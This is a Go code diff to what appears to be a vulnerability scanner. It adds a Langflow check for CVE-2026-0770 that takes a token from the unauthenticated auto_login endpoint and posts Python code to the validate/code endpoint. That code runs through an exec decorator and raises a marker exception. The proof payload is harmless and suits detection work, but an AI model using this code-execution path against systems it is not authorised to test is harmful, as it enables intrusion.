@@ -25,6 +25,7 @@ func init() { engine.Register(Langflow{}) }
 const (
 	ruleLangflowValidate = "app.langflow.cve-2025-3248"
 	ruleLangflowPublic   = "app.langflow.cve-2026-33017"
+	ruleLangflowAutoCode = "app.langflow.cve-2026-0770"
 )
 
 // Langflow checks Langflow for CVE-2025-3248 (before 1.3.0):
@@ -49,6 +50,13 @@ const (
 // marker and a product, reads the build's events (with the token), and
 // deletes the flow. The marker and product in an error event are the
 // finding. 1.9.0 builds the stored flow.
+//
+// CVE-2026-0770: anyone whom /api/v1/auto_login signs in (as Langflow
+// ships, with no API key asked) has /api/v1/validate/code run their code.
+// Where auto_login hands out a token, it posts the same function with it:
+// the marker and product in the errors are the finding. Releases reported
+// fixed (after 1.7.3) still run it in test/labs/langflow (1.8.1, 1.9.0):
+// auto-login itself is the exposure, so the release isn't held against it.
 type Langflow struct{}
 
 func (Langflow) Meta() engine.Meta {
@@ -64,7 +72,7 @@ func (Langflow) Meta() engine.Meta {
 			"flow (yawast-<random>), builds it without credentials with a component that raises an exception holding a " +
 			"product (CVE-2026-33017), and deletes the flow."}},
 		Tags:  []string{"apps", "langflow", "python", "ai", "rce"},
-		Rules: []string{ruleLangflowValidate, ruleLangflowPublic},
+		Rules: []string{ruleLangflowValidate, ruleLangflowPublic, ruleLangflowAutoCode},
 	}
 }
 
@@ -83,6 +91,7 @@ func (Langflow) Run(ctx context.Context, env *engine.Env) error {
 	if env.Allows(engine.Intrusive) {
 		langflowPublic(ctx, env, v.Version)
 	}
+	langflowAutoLogin(ctx, env, v.Version)
 	if pv, ok := versions.ParseVersion(v.Version); ok {
 		fixed, _ := versions.ParseVersion("1.3.0")
 		if versions.Compare(pv, fixed) >= 0 {
@@ -207,4 +216,36 @@ func langflowPublic(ctx context.Context, env *engine.Env, version string) {
 				Method: http.MethodPost, Parameter: "data", ParameterIn: "body"}, Evidence: ev})
 		return
 	}
+}
+
+// langflowAutoLogin is CVE-2026-0770's probe: the validation proof, with a
+// token /api/v1/auto_login hands to anyone.
+func langflowAutoLogin(ctx context.Context, env *engine.Env, version string) {
+	login := langflowCall(ctx, env, http.MethodGet, "/api/v1/auto_login", nil, nil)
+	var t struct {
+		Token string `json:"access_token"`
+	}
+	if login == nil || login.Response.StatusCode != http.StatusOK || json.Unmarshal(login.Body, &t) != nil || t.Token == "" {
+		return
+	}
+	m := make([]byte, 6)
+	_, _ = rand.Read(m)
+	marker := "yawast" + hex.EncodeToString(m) + "-"
+	a, b := airflowFactor(), airflowFactor()
+	code := fmt.Sprintf("@exec(\"raise Exception('%s'+str(%d*%d))\")\ndef yawast():\n  pass\n", marker, a, b)
+	ex := langflowCall(ctx, env, http.MethodPost, "/api/v1/validate/code", map[string]string{"code": code},
+		map[string]string{"Authorization": "Bearer " + t.Token})
+	want := marker + strconv.FormatInt(a*b, 10)
+	if ex == nil || !bytes.Contains(ex.Body, []byte(want)) {
+		return
+	}
+	ev := ex.Evidence()
+	ev.Payload = "Authorization: Bearer <a token from /api/v1/auto_login>\n" + code
+	ev.Highlight = want
+	ev.Data = map[string]string{"version": version, "shown": "/api/v1/auto_login signed yawast in without credentials, and " +
+		"with its token /api/v1/validate/code ran the function's decorator: the errors held the product it computed"}
+	ev.Related = append(ev.Related, login.Exchange("The token auto_login handed out"))
+	env.Emit(finding.Finding{RuleID: ruleLangflowAutoCode, Confidence: finding.ConfidenceCertain,
+		Location: finding.Location{URL: ex.Request.URL.String(), Method: http.MethodPost, Parameter: "code", ParameterIn: "body"},
+		Evidence: ev})
 }
